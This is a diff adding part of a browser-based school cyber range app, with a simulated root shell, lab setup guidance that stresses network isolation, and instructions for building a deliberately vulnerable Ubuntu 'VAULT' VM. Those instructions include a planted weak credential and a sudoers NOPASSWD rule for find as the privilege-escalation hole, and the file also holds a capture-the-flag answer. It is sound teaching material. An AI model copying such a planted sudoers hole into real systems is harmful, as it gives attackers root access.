+      if (has(lc, "cat", "root.txt")) return [L("cr{gtfobins_for_the_win}", "ok")];
+      if (lc === "whoami" || lc === "id") return [L("root", "ok")];
+      if (lc === "ls" || lc.startsWith("ls ")) return lines("root.txt  .bash_history");
+      if (has(lc, "cat", "auth.log")) return lines("... sudo: deploy : TTY=pts/0 ; USER=root ; COMMAND=/usr/bin/find ...\n(this line is exactly what Wazuh rule 5402 alerts on)");
+      return [L(lc.split(" ")[0] + ": you're root. Read /root/root.txt", "sys")];
+    }
+    return null;
+  },
+  lab: `
+    <p>Build your own "VAULT" box to make this real, and it becomes a repeatable final exam.</p>
+    <ol>
+      <li>Fresh Ubuntu Server VM. Add a <code>deploy</code> user with a weak password.</li>
+      <li>Apache serving a page whose comment points to <code>/var/www/html/backup.txt</code> containing <code>deploy:Spr1ng2024!</code>.</li>
+      <li>Plant <code>~deploy/user.txt</code> and <code>/root/root.txt</code> with your flags.</li>
+      <li>The privesc: <code>echo 'deploy ALL=(root) NOPASSWD: /usr/bin/find' | sudo tee /etc/sudoers.d/deploy</code>.</li>
+      <li>Install the Wazuh agent on it so the whole attack lights up the dashboard — students attack, then switch to the SOC chair and see their own footprints.</li>
+    </ol>
+    <div class="callout">This is also how commercial ranges are built. Once you have one box scripted, swap the vuln (a different GTFOBins binary, a different leaked-cred path) and you've got a new exam in ten minutes. For ready-made boxes, point them at <b>HackTheBox</b> and <b>TryHackMe</b> once they've earned it here.</div>`,
+});
+
+ 
+const LAB_SETUP = `
+  <p>The browser rooms teach the moves with no setup. This is how you build the real bench so students run the exact same attacks on live VMs. Plan for a long first session, then it's reusable all year.</p>
+
+  <h3>1. One rule above all: isolate the network</h3>
+  <div class="callout warn">Attack tools must never touch the school network or the internet. Put every lab VM on a <b>host-only</b> or <b>internal</b> network in VirtualBox/VMware, with no bridged adapter and no NAT on the targets. Kali can have a second NAT adapter <i>only</i> for downloading tools, switched off during exercises. A scan that escapes onto the district LAN is how programs get shut down.</div>
+
+  <h3>2. Per-PC plan (16 GB RAM)</h3>
+  <p>Each student PC runs its own two-VM pair, fully self-contained:</p>
+  <table class="grid">
+    <tr><th>VM</th><th>RAM</th><th>Role</th></tr>
+    <tr><td class="mono">Kali or Parrot</td><td>4–6 GB</td><td>the attacker: every tool in the rooms ships preinstalled</td></tr>
+    <tr><td class="mono">Metasploitable 2</td><td>1 GB</td><td>the punching bag: recon, Metasploit, Hydra/John, sqlmap</td></tr>
+    <tr><td class="mono">(swap in) Ubuntu "VAULT"</td><td>1–2 GB</td><td>the capstone box you build once</td></tr>
+  </table>
+  <p>That leaves headroom for the host OS. Students don't run every target at once — load Metasploitable for the offense rooms, the Ubuntu box for the capstone.</p>
+
+  <h3>3. Build order (do this once, then clone/snapshot)</h3>
+  <ol>
+    <li><b>Hypervisor:</b> VirtualBox (free) on each PC. Create one <b>Host-Only</b> network, e.g. 10.0.0.0/24, DHCP off or on — your call.</li>
+    <li><b>Attacker:</b> download the official <b>Kali</b> (or <b>Parrot Security</b>) VirtualBox image, import, set its adapter to Host-Only. Everything in the rooms — nmap, metasploit-framework, hydra, john, sqlmap, burpsuite, ghidra — is already there or one <code>apt install</code> away.</li>
+    <li><b>Metasploitable 2:</b> download from Rapid7/SourceForge, import, Host-Only adapter. Login <code>msfadmin</code>/<code>msfadmin</code>. Add your flag files (each room's Real lab tab says where).</li>
+    <li><b>Defense:</b> a <b>Wazuh</b> all-in-one VM (4 GB) OR <b>Security Onion</b> if you have a spare machine; install the Wazuh agent on the targets. For Snort/Suricata, install on Kali or a small sensor VM.</li>
+    <li><b>Capstone box:</b> build the Ubuntu "VAULT" VM per the Capstone room's Real lab tab.</li>
+    <li><b>Snapshot everything</b> once it's clean and working. "Students break the box" is the point — they <b>Restore snapshot</b> to reset in 10 seconds. Snapshots are the single biggest time-saver you have.</li>
+  </ol>
+
+  <h3>4. Deploying to a class</h3>
+  <ul>
+    <li>Build one PC perfectly, then <b>export the VMs</b> (.ova) to a USB SSD or network share and import on every other PC. Don't build 20 times.</li>
+    <li>Keep a "golden" copy of each .ova offline so a wrecked lab is a 20-minute restore, not a rebuild.</li>
+    <li>If PCs are too weak for two VMs, run the targets once on a shared box and have Kali VMs reach them over the host-only net — but per-PC pairs are cleaner and teach networking better.</li>
+  </ul>
+
+  <h3>5. Which room maps to which real lab</h3>
+  <table class="grid">
+    <tr><th>Room</th><th>Real target</th></tr>
+    <tr><td>Recon, Metasploit, Credentials, Web</td><td class="mono">Metasploitable 2 (+ DVWA/Juice Shop for web)</td></tr>
+    <tr><td>IDS (Snort/Suricata)</td><td class="mono">Snort/Suricata on Kali, replaying a capture you record while attacking</td></tr>
+    <tr><td>SIEM triage (Wazuh)</td><td class="mono">Wazuh manager + agent on the target; attack it, read the dashboard</td></tr>
+    <tr><td>Reverse engineering</td><td class="mono">Ghidra on Kali + a crackme you compile (source in the room)</td></tr>
+    <tr><td>Capstone</td><td class="mono">the Ubuntu "VAULT" VM, Wazuh agent installed</td></tr>
+  </table>
+
+  <h3>6. Ground rules to post on the wall</h3>
+  <ul>
+    <li>Tools point only at machines <b>inside this lab</b>. Never the school network, never the internet, never another student's host.</li>
+    <li>What you learn here is for defending systems. The same command is a felony against a system you don't own.</li>
+    <li>Break the lab freely — that's what snapshots are for. Break the rules once and you're out.</li>
+  </ul>
+  <p class="muted">Written for a static site: no accounts, no servers, nothing phones home. Host it on your GitHub Pages site next to the Lua material.</p>`;
+
+</script>
+<script>
+ 
+const $ = (s, r = document) => r.querySelector(s);
+const el = (t, cls, html) => { const n = document.createElement(t); if (cls) n.className = cls; if (html != null) n.innerHTML = html; return n; };
+const esc = (s) => String(s).replace(/[&<>"']/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[c]));
+
+const ICONS = {
+  recon: '<path d="M11 4a7 7 0 1 0 0 14 7 7 0 0 0 0-14zm0 0v-2m6.5 13.5L21 19" stroke="#2bb3ff" stroke-width="2" fill="none" stroke-linecap="round"/>',
+  exploit: '<path d="M13 2 4 14h6l-1 8 9-12h-6z" fill="#ef5f6b"/>',
+  creds: '<path d="M7 11V8a5 5 0 0 1 10 0v3m-11 0h12v9H6z" stroke="#f4bf50" stroke-width="2" fill="none"/>',
+  web: '<circle cx="12" cy="12" r="9" stroke="#36d399" stroke-width="2" fill="none"/><path d="M3 12h18M12 3c3 3 3 15 0 18M12 3c-3 3-3 15 0 18" stroke="#36d399" stroke-width="1.5" fill="none"/>',
+  ids: '<path d="M4 14l4-8 4 12 3-7 2 3h3" stroke="#2bb3ff" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"/>',
+  siem: '<path d="M4 19V9m5 10V5m5 14v-7m5 7V8" stroke="#36d399" stroke-width="2.4" fill="none" stroke-linecap="round"/>',
+  re: '<path d="M8 4H5v16h3M16 4h3v16h-3M9 9l3 3-3 3m6-6-3 3 3 3" stroke="#d79cff" stroke-width="1.8" fill="none" stroke-linecap="round" stroke-linejoin="round"/>',
+  flag: '<path d="M6 21V3m0 1h11l-2 4 2 4H6" stroke="#f4bf50" stroke-width="2" fill="none" stroke-linecap="round" stroke-linejoin="round"/>',
+};
+const icon = (k) => `<svg viewBox="0 0 24 24">${ICONS[k] || ICONS.flag}</svg>`;
+
+ 
+function norm(s) { return String(s).trim().toLowerCase().replace(/\s+/g, " "); }
+function hashAnswer(s) {
+  const run = (seed) => {
+    let h = seed >>> 0; const t = "cr|" + norm(s);
+    for (let i = 0; i < t.length; i++) { h ^= t.charCodeAt(i); h = Math.imul(h, 16777619) >>> 0; }
+    return ("0000000" + h.toString(36)).slice(-7);
+  };
+  return run(2166136261) + run(3735928559);
+}
+
+const store = {
+  get(k, d) { try { const v = localStorage.getItem("cspxrange." + k); return v == null ? d : JSON.parse(v); } catch (e) { return d; } },
+  set(k, v) { try { localStorage.setItem("cspxrange." + k, JSON.stringify(v)); } catch (e) {} },
+};
+
+let solved = store.get("solved", {});    
+let instructor = false;
+
+const TRACKS = [
+  { id: "offense", name: "Offense", rooms: ["recon", "msf", "creds", "web"] },
+  { id: "defense", name: "Defense", rooms: ["snort", "wazuh"] },
+  { id: "deep", name: "Reverse engineering & capstone", rooms: ["ghidra", "capstone"] },
+];
+const byId = Object.fromEntries(ROOMS.map((r) => [r.id, r]));
+const allTaskIds = ROOMS.flatMap((r) => r.tasks.map((t) => r.id + ":" + t.id));
+
+function roomSolvedCount(r) { return r.tasks.filter((t) => solved[r.id + ":" + t.id]).length; }
+function roomDone(r) { return roomSolvedCount(r) === r.tasks.length; }
+function order() { return TRACKS.flatMap((t) => t.rooms); }
+function isOpen(id) {
+  if (instructor) return true;
+  const seq = order(); const i = seq.indexOf(id);
+  if (i <= 0) return true;
+  return roomDone(byId[seq[i - 1]]) || roomSolvedCount(byId[id]) > 0;
+}
+
+const RANKS = ["Recruit", "Operator", "Analyst", "Specialist", "Threat Hunter", "Elite"];
+function rank() {
+  const n = allTaskIds.filter((id) => solved[id]).length;
+  const frac = n / allTaskIds.length;
+  const idx = Math.min(RANKS.length - 1, Math.floor(frac * RANKS.length + 1e-9));
+  return { name: RANKS[n === 0 ? 0 : idx], frac, n, total: allTaskIds.length };
+}
+function paintRank() {
+  const r = rank();
+  $("#rank").innerHTML = `<span>${r.n}/${r.total} flags</span><span class="rankbar"><i style="width:${Math.round(r.frac * 100)}%"></i></span><b>${r.name}</b>`;
+}
+
+ 
+function home() {
+  location.hash = "";
+  const app = $("#app");
+  const r = rank();
+  app.innerHTML = `
+    <section class="hero">
+      <div class="eyebrow">Hands-on cyber range</div>
+      <h1>Past Security+. Now do it.</h1>
+      <p>Each room drops you at a live-looking Kali/Parrot shell with a target to break, defend, or pull apart. Capture the flags to advance. Every room also has a <b>Real lab</b> tab: the same attack on actual VMs on your own bench.</p>
+      <div style="margin-top:16px"><button class="btn" id="labBtn">🖧 Lab setup &amp; isolation</button></div>
+    </section>
+    <div class="tracks" id="tracks"></div>`;
+  const tr = $("#tracks");
+  for (const t of TRACKS) {
+    const h = el("div", "track-h", `<h2>${esc(t.name)}</h2><span class="ln"></span>`);
+    tr.appendChild(h);
+    const grid = el("div", "rooms");
+    for (const id of t.rooms) {
+      const room = byId[id];
+      const open = isOpen(id), sc = roomSolvedCount(room), done = roomDone(room);
+      const b = el("button", "room" + (done ? " cleared" : ""));
+      b.disabled = !open;
+      b.innerHTML = `
+        <div class="r-top"><span class="ico">${icon(room.icon)}</span>
+          <div><h3>${esc(room.title)}</h3><div class="meta">${esc(room.tools)}</div></div></div>
+        <p>${esc(room.tagline)}</p>
+        <div class="r-foot">
+          <span class="pill ${room.level}">${room.level.toUpperCase()}</span>
+          ${open ? `<span class="r-prog">${done ? '<span class="done-tag">✓ cleared</span>' : sc + "/" + room.tasks.length + " flags"}</span>` : '<span class="r-prog">🔒 locked</span>'}
+        </div>`;
+      if (open) b.addEventListener("click", () => openRoom(id));
+      grid.appendChild(b);
+    }
+    tr.appendChild(grid);
+  }
+  $("#labBtn").addEventListener("click", () => openInfo("Lab setup & isolation", LAB_SETUP));
+  paintRank();
+}
+
+function openInfo(title, html) {
+  const box = $("#infoBox");
+  $("#infoBody").innerHTML = `<h2>${esc(title)}</h2>${html}<div class="foot" style="margin-top:18px"><button id="infoClose">Close</button></div>`;
+  box.classList.add("open");
+  $("#infoClose").addEventListener("click", () => box.classList.remove("open"));
+}
+
+ 
+let term = null;
+
+function openRoom(id) {
+  location.hash = id;
+  const room = byId[id];
+  const app = $("#app");
+  app.innerHTML = `
+    <div class="crumb"><button id="back">← All rooms</button><span>/</span><span>${esc(room.title)}</span></div>
+    <div class="room-head">
+      <span class="ico">${icon(room.icon)}</span>
+      <div><h1>${esc(room.title)}</h1><div class="sub">${esc(room.tools)} · <span class="pill ${room.level}">${room.level.toUpperCase()}</span></div></div>
+    </div>
+    <div class="layout">
+      <div class="left">
+        <div class="tabs"><button class="on" data-tab="brief">Briefing</button><button data-tab="lab">Real lab</button>${instructor ? '<button data-tab="key">Answer key</button>' : ""}</div>
+        <div class="tabpane on" id="pane-brief"></div>
+        <div class="tabpane" id="pane-lab"></div>
+        ${instructor ? '<div class="tabpane" id="pane-key"></div>' : ""}
+      </div>
+      <div class="right">
+        <div class="term-wrap">
+          <div class="term">
+            <div class="term-bar"><span class="dots"><i style="background:#ef5f6b"></i><i style="background:#f4bf50"></i><i style="background:#36d399"></i></span><span>${esc(room.host || "kali@range")}: terminal</span><span class="host">${esc(room.target || "")}</span></div>
+            <div class="term-log" id="tlog"></div>
+            <form class="term-in" id="tform"><span class="ps" id="tps"></span><input id="tin" autocomplete="off" autocapitalize="off" spellcheck="false" aria-label="terminal input"></form>
+          </div>
+          <div class="term-tips">Type <b>help</b> for this room's commands · <kbd>↑</kbd>/<kbd>↓</kbd> history · <b>clear</b> to wipe</div>
+        </div>
+      </div>
+    </div>`;
+  $("#back").addEventListener("click", home);
+  renderBrief(room);
+  renderLab(room);
+  if (instructor) renderKey(room);
+  app.querySelectorAll(".tabs button").forEach((btn) => btn.addEventListener("click", () => {
+    app.querySelectorAll(".tabs button").forEach((b) => b.classList.toggle("on", b === btn));
+    app.querySelectorAll(".tabpane").forEach((p) => p.classList.toggle("on", p.id === "pane-" + btn.dataset.tab));
+  }));
+  startTerminal(room);
+  paintRank();
+}
+
+function renderBrief(room) {
+  const pane = $("#pane-brief");
+  let html = `<div class="card"><h2>Briefing</h2>${room.brief}</div>`;
+  if (room.concepts) {
+    html += `<div class="card"><h2>What you need</h2>${room.concepts}</div>`;
+  }
+  html += `<div class="card"><h2>Flags</h2><p class="muted">Answers come from what the terminal shows you. Run the right commands, read the output, submit.</p><div id="tasks"></div><div class="win-note" id="winNote">Room cleared. Next room unlocked.</div></div>`;
+  pane.innerHTML = html;
+  const box = $("#tasks");
+  room.tasks.forEach((t) => {
+    const tid = room.id + ":" + t.id;
+    const done = !!solved[tid];
+    const d = el("div", "task" + (done ? " solved" : ""));
+    d.dataset.tid = tid;
+    d.innerHTML = `
+      <div class="q"><span class="n">${t.id}</span>${t.q}</div>
+      <div class="answer-row"><input placeholder="${esc(t.placeholder || "answer")}" value="${done ? "✓ solved" : ""}" ${done ? "disabled" : ""} aria-label="answer for ${t.id}"><button class="btn sm" ${done ? "disabled" : ""}>Submit</button></div>
+      <div class="ans-msg ${done ? "ok" : ""}">${done ? "Correct." : ""}</div>
+      ${t.hint ? `<div class="hintbtn" role="button" tabindex="0">Show hint</div><div class="hint">${t.hint}</div>` : ""}`;
+    const input = $("input", d), submit = $("button", d), msg = $(".ans-msg", d);
+    const check = () => {
+      if (solved[tid]) return;
+      const val = input.value;
+      if (!norm(val)) return;
+      if ((Array.isArray(t.a) ? t.a : [t.a]).includes(hashAnswer(val))) {
+        solved[tid] = true; store.set("solved", solved);
+        d.classList.add("solved"); input.value = "✓ solved"; input.disabled = true; submit.disabled = true;
+        msg.className = "ans-msg ok"; msg.textContent = t.done || "Correct.";
+        paintRank();
+        if (roomDone(room)) $("#winNote").classList.add("show");
+      } else {
+        msg.className = "ans-msg no"; msg.textContent = "Not it. Check the output again.";
+      }
+    };
+    submit.addEventListener("click", check);
+    input.addEventListener("keydown", (e) => { if (e.key === "Enter") check(); });
+    if (t.hint) {
+      const hb = $(".hintbtn", d), hint = $(".hint", d);
+      const tog = () => hint.classList.toggle("show");
+      hb.addEventListener("click", tog);
+      hb.addEventListener("keydown", (e) => { if (e.key === "Enter") tog(); });
+    }
+    box.appendChild(d);
+  });
+  if (roomDone(room)) $("#winNote").classList.add("show");
+}
+
+function renderLab(room) {
+  $("#pane-lab").innerHTML = `<div class="card"><h2>Do it on real VMs</h2>${room.lab}</div>`;
+}
+function renderKey(room) {
+  const rows = room.tasks.map((t) => `<tr><td class="mono">${t.id}</td><td>${t.key || "—"}</td></tr>`).join("");
+  $("#pane-key").innerHTML = `<div class="card"><h2>Answer key</h2><table class="grid"><tr><th>flag</th><th>answer</th></tr>${rows}</table><p class="muted">${room.keyNote || ""}</p></div>`;
+}
+
+ 
+function startTerminal(room) {
+  const log = $("#tlog"), input = $("#tin"), form = $("#tform");
+  const ps = room.prompt || "┌──(kali㉿range)-[~]\n└─$ ";
+  $("#tps").textContent = "$";
+  const state = room.init ? room.init() : {};
+  const hist = []; let hi = 0;
+
+  function write(lines, cmdEcho) {
+    if (cmdEcho != null) {
+      const c = el("div", "cmd");
+      c.innerHTML = `<span class="ps">${esc(promptLabel(state, room))}</span> ${esc(cmdEcho)}`;
+      log.appendChild(c);
+    }
+    const arr = Array.isArray(lines) ? lines : [lines];
+    for (const ln of arr.flat()) {
+      if (ln == null) continue;
+      if (typeof ln === "string") { const d = el("div"); d.textContent = ln; log.appendChild(d); }
+      else { const d = el("div", ln.c || ""); d.textContent = ln.t; log.appendChild(d); }
+    }
+    log.scrollTop = log.scrollHeight;
+  }
+  term = { write, log, state };
+
+  write(room.boot || [{ t: "Connected. Type `help` to begin.", c: "sys" }]);
+
+  function run(raw) {
+    const cmd = raw.trim();
+    write([], raw);
+    if (!cmd) return;
+    hist.push(cmd); hi = hist.length;
+    const lc = cmd.toLowerCase();
+    if (lc === "clear" || lc === "cls") { log.innerHTML = ""; return; }
+    if (lc === "history") { write(hist.map((h, i) => ({ t: " " + (i + 1) + "  " + h, c: "sys" }))); return; }
+    if (lc === "reset-term") { log.innerHTML = ""; Object.assign(state, room.init ? room.init() : {}); write([{ t: "terminal reset.", c: "sys" }]); return; }
+    let res;
+    try { res = room.sim(cmd, state, { write, room }); }
+    catch (e) { res = [{ t: "sim error: " + e.message, c: "bad" }]; }
+    if (res === undefined || res === null) {
+      if (lc === "help") write(genericHelp(room));
+      else write([{ t: "command not found: " + cmd.split(" ")[0] + "  (type `help`)", c: "sys" }]);
+    } else if (res !== true) {
+      write(res);
+    }
+     
+    if (state.__reveal) { flashReveal(state.__reveal); state.__reveal = null; }
+  }
+
+  form.addEventListener("submit", (e) => { e.preventDefault(); const v = input.value; input.value = ""; run(v); });
+  input.addEventListener("keydown", (e) => {
+    if (e.key === "ArrowUp") { if (hi > 0) { hi--; input.value = hist[hi] || ""; e.preventDefault(); } }
+    else if (e.key === "ArrowDown") { if (hi < hist.length) { hi++; input.value = hist[hi] || ""; } }
+  });
+  input.focus();
+}
+function promptLabel(state, room) {
+  if (room.promptOf) return room.promptOf(state);
+  return room.ps || "kali$";
+}
+function genericHelp(room) {
+  return [{ t: (room.help || "Commands for this room:"), c: "sys" }];
+}
+function flashReveal(txt) {
+   
+  const note = $("#tlog").lastElementChild;
+  if (note) note.classList.add("hl");
+}
+
+ 
+function passHash(p) {
+  const run = (seed) => { let h = seed >>> 0; const t = "ml|" + p.trim(); for (let i = 0; i < t.length; i++) { h ^= t.charCodeAt(i); h = Math.imul(h, 16777619) >>> 0; } return ("0000000" + h.toString(36)).slice(-7); };
+  return run(2166136261) + run(3735928559);
+}
+function instructorView() {
+  const box = $("#instrBox"), body = $("#instrBody");
+  if (!instructor) {
+    body.innerHTML = `<h2>Instructor</h2><p class="muted">Unlock every room and show the answer key inside each room. Students' progress stays in their own browser.</p>
+      <div class="row"><input id="ipass" type="password" autocomplete="off" placeholder="passcode" aria-label="passcode"><button class="btn go" id="iunlock">Unlock</button></div>
+      <p class="ans-msg no" id="imsg"></p>
+      <div class="foot" style="margin-top:18px"><button id="iclose">Close</button></div>`;
+  } else {
+    body.innerHTML = `<h2>Instructor — unlocked</h2>
+      <p class="muted">Every room is open and each now has an <b>Answer key</b> tab. This lasts for this visit only.</p>
+      <p class="muted">Setup, isolation and the full build order are in the <b>Lab setup</b> room notes and in each room's Real lab tab.</p>
+      <div class="foot" style="margin-top:8px"><button id="ireset">Reset all student progress on this device</button><button id="iclose">Close</button></div>`;
+  }
+  box.classList.add("open");
+  const close = () => box.classList.remove("open");
+  if ($("#iclose")) $("#iclose").addEventListener("click", close);
+  if ($("#iunlock")) {
+    const go = () => { if (passHash($("#ipass").value) === "0ki66v81xnitna") { instructor = true; close(); route(true); } else $("#imsg").textContent = "Wrong passcode."; };
+    $("#iunlock").addEventListener("click", go);
+    $("#ipass").addEventListener("keydown", (e) => { if (e.key === "Enter") go(); });
+  }
+  if ($("#ireset")) $("#ireset").addEventListener("click", () => { if (confirm("Erase all saved progress on this device?")) { solved = {}; store.set("solved", solved); close(); route(true); } });
+}
+
+ 
+function mountFooter() {
+  const f = el("div", "foot");
+  f.innerHTML = `<span>CSPX Range · runs entirely in your browser · progress saved on this device</span><button id="instrBtn">Instructor</button>`;
+  $("#app").appendChild(f);
+  $("#instrBtn").addEventListener("click", instructorView);
+}
+function route(force) {
+  const id = location.hash.replace(/^#/, "");
+  if (id && byId[id] && isOpen(id)) openRoom(id);
+  else home();
+  mountFooter();
+}
+$("#homeBtn").addEventListener("click", () => { home(); mountFooter(); });
+$("#instrBox").addEventListener("click", (e) => { if (e.target.id === "instrBox") e.target.classList.remove("open"); });
+$("#infoBox").addEventListener("click", (e) => { if (e.target.id === "infoBox") e.target.classList.remove("open"); });
+window.addEventListener("hashchange", () => route());
+document.addEventListener("keydown", (e) => { if (e.key === "Escape") document.querySelectorAll(".overlay.open").forEach((o) => o.classList.remove("open")); });
+route();
+
+</script>
+</body>
+</html>
